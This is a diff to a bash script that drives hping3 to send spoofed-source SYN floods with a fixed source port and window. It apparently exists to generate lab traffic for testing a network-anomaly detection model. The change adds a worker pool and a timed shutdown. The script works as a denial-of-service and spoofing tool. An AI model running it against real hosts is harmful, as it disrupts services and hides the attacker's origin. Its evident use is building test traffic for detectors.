@@ -6,6 +6,9 @@
 # port entropy and fingerprint diversity give this one away, so a model
 # that only learned to key on entropy or TTL variance misses it.
 #
+# Concurrency capped at WORKER_COUNT, see low_and_slow for why: one
+# process per source overwhelmed the lab attacker VM's 2 vCPUs.
+#
 # Usage: sudo ./port_fixed_flood [targets_file] [source_ips_file] [duration_s] [pps_per_target]
 
 set -e
@@ -15,31 +18,38 @@ DURATION="${3:-300}"
 PPS="${4:-80}"
 FIXED_PORT=51337
 FIXED_WINDOW=512
+WORKER_COUNT=20
 
 mapfile -t TARGETS < "$TARGETS_FILE"
 mapfile -t SOURCES < "$SOURCES_FILE"
 END=$((SECONDS + DURATION))
 PIDS=()
+[[ "$WORKER_COUNT" -gt "${#SOURCES[@]}" ]] && WORKER_COUNT=${#SOURCES[@]}
 
-per_source_us=$(( 1000000 * ${#SOURCES[@]} / (PPS * ${#TARGETS[@]}) ))
+per_source_us=$(( 1000000 * WORKER_COUNT / (PPS * ${#TARGETS[@]}) ))
 [[ "$per_source_us" -lt 1000 ]] && per_source_us=1000
 
 worker() {
-    local src="$1" dst_ip="$2" dst_port="$3"
+    local wid="$1" dst_ip="$2" dst_port="$3"
+    local i=0
     while [[ $SECONDS -lt $END ]]; do
+        local src="${SOURCES[$(( (wid + i * WORKER_COUNT) % ${#SOURCES[@]} ))]}"
         local ttl=$(( RANDOM % 64 + 40 ))
         hping3 -S -p "$dst_port" -a "$src" -k -s "$FIXED_PORT" -w "$FIXED_WINDOW" \
             --ttl "$ttl" -c 20 -i "u${per_source_us}" "$dst_ip" >/dev/null 2>&1 || true
+        i=$((i + 1))
     done
 }
 
 for target in "${TARGETS[@]}"; do
-    for src in "${SOURCES[@]}"; do
-        worker "$src" "${target%%:*}" "${target##*:}" &
+    for ((w = 0; w < WORKER_COUNT; w++)); do
+        worker "$w" "${target%%:*}" "${target##*:}" &
         PIDS+=($!)
     done
 done
 
-echo "port_fixed_flood: ${#PIDS[@]} workers, fixed src port $FIXED_PORT, about ${PPS} pps per target, ${DURATION}s"
+echo "port_fixed_flood: ${#PIDS[@]} workers cycling ${#SOURCES[@]} sources, fixed src port $FIXED_PORT, about ${PPS} pps per target, ${DURATION}s"
+sleep "$DURATION"
+kill "${PIDS[@]}" 2>/dev/null || true
 wait "${PIDS[@]}" 2>/dev/null || true
 echo "Done."
